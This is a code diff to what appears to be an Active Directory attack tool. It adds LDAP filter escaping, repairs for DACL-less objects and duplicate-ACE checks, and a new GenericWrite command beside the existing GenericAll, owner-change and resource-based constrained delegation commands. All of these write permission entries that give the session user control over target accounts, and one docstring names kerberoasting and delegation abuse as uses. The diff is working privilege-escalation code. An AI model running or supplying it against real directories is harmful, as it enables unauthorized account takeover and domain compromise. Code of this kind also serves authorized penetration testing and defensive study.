@@ -10,16 +10,80 @@ import atexit
 import heapq
 import shlex
 
+# ADS right masks used by dacledit/BloodyAD/PowerView-style ACE grants (the
+# standard "object generic mapping" for AD objects, [MS-ADTS]).
+GENERIC_ALL_MASK = 0xF01FF      # 983551 -- full control
+GENERIC_WRITE_MASK = 0x20028    # 131112 -- WriteProperty on all properties + self-write
+
+
+def _escape_filter_chars(value):
+    """Escape RFC 4515 special characters for safe LDAP filter embedding."""
+    out = []
+    for ch in str(value):
+        if ch in "\\*()\x00":
+            out.append("\\%02x" % ord(ch))
+        else:
+            out.append(ch)
+    return "".join(out)
+
+
+def _ensure_dacl(sd):
+    """Return sd['Dacl'], creating an empty (but present) one first if the
+    object currently has none. Without this, appending an ACE to a protected
+    or DACL-less object crashes with AttributeError: 'NoneType' object has no
+    attribute 'aces' -- the same class of crash as the unguarded-None bug in
+    setpass, just one layer deeper (an empty/absent DACL instead of an
+    absent password)."""
+    from impacket.ldap.ldaptypes import ACL
+
+    dacl = sd['Dacl'] if 'Dacl' in sd.fields else None
+    if dacl is None:
+        dacl = ACL()
+        dacl['AclRevision'] = 2
+        dacl['Sbz1'] = 0
+        dacl['Sbz2'] = 0
+        dacl.aces = []
+        sd['Dacl'] = dacl
+        sd['Control'] = sd['Control'] | 0x0004  # SE_DACL_PRESENT
+    elif not hasattr(dacl, "aces") or dacl.aces is None:
+        dacl.aces = []
+    return dacl
+
+
+def _has_matching_ace(dacl, sid_raw, mask):
+    """True if dacl already grants at least `mask` to sid_raw via a plain
+    ACCESS_ALLOWED_ACE. Used so re-running genericall/genericwrite/addrbcd
+    against the same target doesn't keep stacking duplicate ACEs."""
+    try:
+        target_sid = LDAP_SID(sid_raw).formatCanonical()
+    except Exception:
+        return False
+    for ace in getattr(dacl, "aces", None) or []:
+        try:
+            if ace['AceType'] != 0x00:  # ACCESS_ALLOWED_ACE_TYPE only
+                continue
+            ace_data = ace['Ace']
+            ace_sid = ace_data['Sid'].formatCanonical()
+            ace_mask = ace_data['Mask']['Mask']
+            if ace_sid == target_sid and (ace_mask & mask) == mask:
+                return True
+        except Exception:
+            continue
+    return False
+
+
 def cmd_setowner(conn, base_dn, target_user, sess_user):
     print(f"[*] Attempting to set owner of '{target_user}' to '{sess_user}'")
 
-    conn.search(base_dn, f"(sAMAccountName={sess_user})", attributes=['objectSid'])
+    esc_sess_user = _escape_filter_chars(sess_user)
+    conn.search(base_dn, f"(sAMAccountName={esc_sess_user})", attributes=['objectSid'])
     if not conn.entries:
         print(f"[bold red][-] Could not resolve SID for current user {sess_user}[/bold red]")
         return
     owner_sid_raw = conn.entries[0]['objectSid'].raw_values[0]
 
-    conn.search(base_dn, f"(sAMAccountName={target_user})", attributes=['distinguishedName'])
+    esc_target_user = _escape_filter_chars(target_user)
+    conn.search(base_dn, f"(sAMAccountName={esc_target_user})", attributes=['distinguishedName'])
     if not conn.entries:
         print(f"[bold red][-] Could not resolve target user {target_user}[/bold red]")
         return
@@ -63,13 +127,13 @@ def cmd_addrbcd(conn, base_dn, target, service):
     if target.startswith("CN="):
         target_dn = target
     elif target.startswith("S-1-"):
-        conn.search(base_dn, f"(objectSid={target})", attributes=["distinguishedName"])
+        conn.search(base_dn, f"(objectSid={_escape_filter_chars(target)})", attributes=["distinguishedName"])
         if not conn.entries:
             print(f"[bold red][-] Could not resolve target DN for SID {target}[/bold red]")
             return
         target_dn = str(conn.entries[0].distinguishedName)
     else:
-        conn.search(base_dn, f"(sAMAccountName={target})", attributes=["distinguishedName"])
+        conn.search(base_dn, f"(sAMAccountName={_escape_filter_chars(target)})", attributes=["distinguishedName"])
         if not conn.entries:
             print(f"[bold red][-] Could not resolve target '{target}'[/bold red]")
             return
@@ -82,7 +146,8 @@ def cmd_addrbcd(conn, base_dn, target, service):
         sid_obj.fromCanonical(service)
         service_sid = sid_obj.getData()
     else:
-        conn_filter = f"(distinguishedName={service})" if service.startswith("CN=") else f"(sAMAccountName={service})"
+        conn_filter = (f"(distinguishedName={_escape_filter_chars(service)})" if service.startswith("CN=")
+                       else f"(sAMAccountName={_escape_filter_chars(service)})")
         conn.search(base_dn, conn_filter, attributes=["objectSid", "distinguishedName"])
         if not conn.entries:
             print(f"[bold red][-] Could not resolve SID for service '{service}'[/bold red]")
@@ -140,6 +205,10 @@ def cmd_addrbcd(conn, base_dn, target, service):
         sd['GroupSid'] = null_sid
 
     if not fresh:
+        dacl = _ensure_dacl(sd)  # guards against a protected/DACL-less SD, not just a missing-attribute one
+        if _has_matching_ace(dacl, service_sid, 0x00010000):
+            print(f"[yellow][!] {service} already has RBCD rights on {target}; nothing to add.[/yellow]")
+            return
         # ACE granting ADS_RIGHT_DS_CONTROL_ACCESS (0x00010000) to service SID
         nace = ACE()
         nace['AceType'] = 0x00  # ACCESS_ALLOWED_ACE_TYPE
@@ -151,7 +220,7 @@ def cmd_addrbcd(conn, base_dn, target, service):
         acedata['Sid'] = LDAP_SID(service_sid)
 
         nace['Ace'] = acedata
-        sd['Dacl'].aces.append(nace)
+        dacl.aces.append(nace)
     new_sd_raw = sd.getData()
 
     # Use MODIFY_ADD if attribute doesn't exist yet, MODIFY_REPLACE otherwise
@@ -167,16 +236,20 @@ def cmd_addrbcd(conn, base_dn, target, service):
         print(f"[bold red][-] Failed to set RBCD: {conn.result['description']}[/bold red]")
 
 
-def cmd_genericall(conn, base_dn, target_user, sess_user):
-    print(f"[*] Attempting to grant GenericAll on '{target_user}' to '{sess_user}'")
+def _grant_access(conn, base_dn, target_user, sess_user, mask, label):
+    """Shared implementation behind cmd_genericall / cmd_genericwrite: grant
+    `mask` on `target_user`'s nTSecurityDescriptor to `sess_user`'s SID."""
+    print(f"[*] Attempting to grant {label} on '{target_user}' to '{sess_user}'")
 
-    conn.search(base_dn, f"(sAMAccountName={sess_user})", attributes=['objectSid'])
+    esc_sess_user = _escape_filter_chars(sess_user)
+    conn.search(base_dn, f"(sAMAccountName={esc_sess_user})", attributes=['objectSid'])
     if not conn.entries:
         print(f"[bold red][-] Could not resolve SID for current user {sess_user}[/bold red]")
         return
     session_sid_raw = conn.entries[0]['objectSid'].raw_values[0]
 
-    conn.search(base_dn, f"(sAMAccountName={target_user})", attributes=['distinguishedName'])
+    esc_target_user = _escape_filter_chars(target_user)
+    conn.search(base_dn, f"(sAMAccountName={esc_target_user})", attributes=['distinguishedName'])
     if not conn.entries:
         print(f"[bold red][-] Could not resolve target user {target_user}[/bold red]")
         return
@@ -193,9 +266,13 @@ def cmd_genericall(conn, base_dn, target_user, sess_user):
 
     current_sd_raw = conn.entries[0]['nTSecurityDescriptor'].raw_values[0]
 
-    from impacket.ldap.ldaptypes import SR_SECURITY_DESCRIPTOR, LDAP_SID, ACE, ACCESS_ALLOWED_ACE, ACCESS_MASK
     sd = SR_SECURITY_DESCRIPTOR()
     sd.fromString(current_sd_raw)
+
+    dacl = _ensure_dacl(sd)
+    if _has_matching_ace(dacl, session_sid_raw, mask):
+        print(f"[yellow][!] {sess_user} already has {label} on {target_user}; nothing to add.[/yellow]")
+        return
 
     nace = ACE()
     nace['AceType'] = 0x00
@@ -203,12 +280,12 @@ def cmd_genericall(conn, base_dn, target_user, sess_user):
 
     acedata = ACCESS_ALLOWED_ACE()
     acedata['Mask'] = ACCESS_MASK()
-    acedata['Mask']['Mask'] = 983551
+    acedata['Mask']['Mask'] = mask
     acedata['Sid'] = LDAP_SID(session_sid_raw)
 
     nace['Ace'] = acedata
 
-    sd['Dacl'].aces.append(nace)
+    dacl.aces.append(nace)
     new_sd_raw = sd.getData()
 
     changes = {'nTSecurityDescriptor': [(MODIFY_REPLACE, [new_sd_raw])]}
@@ -216,8 +293,21 @@ def cmd_genericall(conn, base_dn, target_user, sess_user):
     conn.modify(target_dn, changes, controls=ctrls)
 
     if conn.result["result"] == 0:
-        print(f"[bold green][+] Successfully granted GenericAll on '{target_user}' to '{sess_user}'[/bold green]")
-
+        print(f"[bold green][+] Successfully granted {label} on '{target_user}' to '{sess_user}'[/bold green]")
     else:
-        print(f"[bold red][-] Failed to grant GenericAll: {conn.result['description']}[/bold red]")
+        print(f"[bold red][-] Failed to grant {label}: {conn.result['description']}[/bold red]")
+
+
+def cmd_genericall(conn, base_dn, target_user, sess_user):
+    _grant_access(conn, base_dn, target_user, sess_user, GENERIC_ALL_MASK, "GenericAll")
+
+
+def cmd_genericwrite(conn, base_dn, target_user, sess_user):
+    """Grant GenericWrite (WriteProperty on all properties) on target_user to
+    sess_user. Enough to, e.g., set servicePrincipalName (kerberoasting setup),
+    msDS-AllowedToDelegateTo (constrained delegation), or logonHours -- but
+    unlike GenericAll, NOT enough to change the target's password, take
+    ownership, or edit the DACL itself (no WRITE_DAC/WRITE_OWNER/User-Force-
+    Change-Password bit in this mask)."""
+    _grant_access(conn, base_dn, target_user, sess_user, GENERIC_WRITE_MASK, "GenericWrite")
 
